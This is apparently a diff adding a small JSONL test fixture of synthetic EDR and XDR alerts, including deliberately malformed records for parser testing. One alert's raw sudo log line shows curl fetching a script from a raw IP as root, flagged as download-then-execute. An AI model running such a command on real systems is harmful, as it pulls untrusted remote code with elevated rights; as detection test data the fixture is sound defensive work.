@@ -1,0 +1,5 @@
+{"engine":"example-edr","engine_version":"2.3.1","rule_id":"EDR-1001","rule_name":"Agent CLI spawned curl to raw IP","severity":"high","time":"2026-10-25T10:00:05Z","host":"web-01","raw_ref":"auth.log:2","raw":{"message":"Oct 25 10:00:05 web-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s http://203.0.113.9/x.sh"}}
+{"time":1761386410000,"class_uid":2004,"severity_id":3,"severity":"Medium","finding_info":{"uid":"f-77","title":"Suspicious download","analytic":{"uid":"AN-9","name":"Download then execute"}},"metadata":{"version":"1.3.0","product":{"name":"example-xdr","version":"9.1"}},"device":{"hostname":"web-01"},"raw_data":"synthetic raw event"}
+{"engine":"example-edr","rule_id":"EDR-1002","time":"not a time"}
+{"time":1761386410000,"class_uid":2003,"finding_info":{"uid":"x"},"metadata":{"product":{"name":"p"}}}
+{"engine":"example-edr","time":"2026-10-25T10:00:05Z","rule_name":"no rule id"}
